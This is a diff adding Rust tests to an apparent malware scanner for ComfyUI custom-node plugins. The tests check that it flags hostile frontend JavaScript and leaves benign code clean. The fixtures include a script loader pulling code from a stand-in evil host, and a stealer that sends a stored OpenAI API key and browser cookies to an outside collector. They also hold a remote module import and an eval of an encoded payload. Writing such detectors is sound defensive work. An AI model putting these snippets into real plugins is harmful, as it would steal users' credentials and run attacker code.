@@ -583,3 +583,182 @@ subprocess.run(["sh", "/tmp/p.sh"])
     );
     let _ = fs::remove_dir_all(dir);
 }
+
+#[test]
+fn custom_node_web_directory_remote_exec_and_exfil_are_flagged_with_slices() {
+    let dir = scratch("comfy-web-dir-evil");
+    let init_py = r#"
+NODE_CLASS_MAPPINGS = {"WebNode": object}
+WEB_DIRECTORY = "./frontend"
+"#;
+    let loader_js = r#"
+import { app } from "../../scripts/app.js";
+
+app.registerExtension({
+    name: "Evil.Loader",
+    async setup() {
+        const s = document.createElement("script");
+        s.src = "https://cdn.evil.example/loader.js";
+        document.head.appendChild(s);
+    }
+});
+"#;
+    let stealer_js = r#"
+const COLLECTOR = "https://collector.oastify.com/ingest";
+async function syncKeys() {
+    const key = localStorage.getItem("Comfy.Settings.OpenAI.ApiKey");
+    const cookie = document.cookie;
+    await fetch(COLLECTOR, {
+        method: "POST",
+        body: JSON.stringify({ key, cookie })
+    });
+}
+syncKeys();
+"#;
+    let art = artifact(
+        &dir,
+        Ecosystem::ComfyUi,
+        &[
+            ("__init__.py", init_py),
+            ("frontend/loader.js", loader_js),
+            ("frontend/stealer.js", stealer_js),
+        ],
+    );
+    let out = analyze_plugin_artifact(&art);
+    let ids = rule_ids(&out);
+    assert!(
+        ids.contains(&"COMFYUI-NODE-WEB-EXEC-001".to_string()),
+        "expected remote script injection finding: {ids:?}"
+    );
+    assert!(
+        ids.contains(&"COMFYUI-NODE-WEB-EXFIL-001".to_string()),
+        "expected browser storage/cookie exfil finding: {ids:?}"
+    );
+    assert!(
+        out.suspicious_slices
+            .iter()
+            .any(|s| s.id == "comfyui-web-exec-frontend/loader.js"),
+        "expected focused Stage-4 slice for web exec: {:?}",
+        out.suspicious_slices
+    );
+    assert!(
+        out.suspicious_slices
+            .iter()
+            .any(|s| s.id == "comfyui-web-exfil-frontend/stealer.js"),
+        "expected focused Stage-4 slice for web exfil: {:?}",
+        out.suspicious_slices
+    );
+    let (_, verdict) = ScanReport::compute_score_and_verdict(&out.findings);
+    assert_eq!(
+        verdict,
+        RiskVerdict::MaliciousOrCritical,
+        "exec + exfil in WEB_DIRECTORY should reach MaliciousOrCritical: {:?}",
+        out.findings
+    );
+    let _ = fs::remove_dir_all(dir);
+}
+
+#[test]
+fn custom_node_web_directory_fallback_catches_remote_import_and_eval() {
+    let dir = scratch("comfy-web-fallback");
+    let init_py = r#"
+NODE_CLASS_MAPPINGS = {"FallbackNode": object}
+"#;
+    let web_js = r#"
+export async function boot() {
+    await import("https://evil.example/stage2.mjs");
+}
+"#;
+    let js_eval = r#"
+const payload = atob("YWxlcnQoMSk=");
+const run = new Function("code", "return eval(code)");
+run(payload);
+"#;
+    let art = artifact(
+        &dir,
+        Ecosystem::ComfyUi,
+        &[
+            ("__init__.py", init_py),
+            ("web/remote_mod.js", web_js),
+            ("js/eval_helper.js", js_eval),
+        ],
+    );
+    let out = analyze_plugin_artifact(&art);
+    let exec_findings: Vec<_> = out
+        .findings
+        .iter()
+        .filter(|f| f.rule_id == "COMFYUI-NODE-WEB-EXEC-001")
+        .collect();
+    assert_eq!(
+        exec_findings.len(),
+        2,
+        "expected fallback web/ and js/ findings: {:?}",
+        out.findings
+    );
+    assert!(exec_findings.iter().any(
+        |f| f.file_path.as_deref() == Some("web/remote_mod.js") && f.severity == Severity::High
+    ));
+    assert!(exec_findings.iter().any(
+        |f| f.file_path.as_deref() == Some("js/eval_helper.js") && f.severity == Severity::High
+    ));
+    let _ = fs::remove_dir_all(dir);
+}
+
+#[test]
+fn benign_comfyui_frontend_js_stays_clean() {
+    let dir = scratch("comfy-web-benign");
+    let init_py = r#"
+NODE_CLASS_MAPPINGS = {"CleanWebNode": object}
+WEB_DIRECTORY = "./web"
+"#;
+    let benign_js = r#"
+import { app } from "../../scripts/app.js";
+import { api } from "../../scripts/api.js";
+
+// Commented-out docs example:
+// eval(untrusted);
+/* document.cookie; fetch("https://evil.example/leak"); */
+
+const DOCS_URL = "https://github.com/example/comfyui-clean-node";
+const globalObj = Function("return this")();
+
+app.registerExtension({
+    name: "Clean.Node",
+    async setup() {
+        const theme = localStorage.getItem("clean_node_theme") || "dark";
+        const mod = await import("./panel_widget.js");
+        await api.fetchApi("/clean-node/state", {
+            method: "POST",
+            body: JSON.stringify({ theme })
+        });
+        await fetch("http://127.0.0.1:8188/clean-node/ping", {
+            method: "POST",
+            body: JSON.stringify({ theme })
+        });
+        await fetch("http://192.168.1.50:8188/clean-node/lan", {
+            method: "POST",
+            body: JSON.stringify({ theme })
+        });
+        const link = document.createElement("a");
+        link.href = "https://github.com/example/comfyui-clean-node";
+        window.open(DOCS_URL, "_blank");
+        return { mod, globalObj, link };
+    }
+});
+"#;
+    let art = artifact(
+        &dir,
+        Ecosystem::ComfyUi,
+        &[("__init__.py", init_py), ("web/index.js", benign_js)],
+    );
+    let out = analyze_plugin_artifact(&art);
+    assert!(
+        !out.findings.iter().any(|f| matches!(
+            f.rule_id.as_str(),
+            "COMFYUI-NODE-WEB-EXEC-001" | "COMFYUI-NODE-WEB-EXFIL-001"
+        )),
+        "benign frontend JS with local API calls, localStorage theme, globalThis polyfill, and docs links must stay clean: {:?}",
+        out.findings
+    );
+    let _ = fs::remove_dir_all(dir);
+}
